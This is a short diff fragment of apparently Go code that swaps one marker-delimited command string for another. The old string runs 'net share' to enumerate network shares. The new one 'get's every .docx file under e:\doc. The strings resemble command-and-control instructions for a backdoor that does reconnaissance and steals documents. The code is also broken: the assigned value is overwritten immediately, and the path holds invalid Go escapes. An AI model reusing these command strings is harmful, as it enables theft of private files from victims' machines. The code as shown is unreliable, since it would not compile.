@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`net share`^^_^^"
+                center = "^^_^^`get`e:\doc\*.docx`^^_^^"
 		center = pos
 		
 		
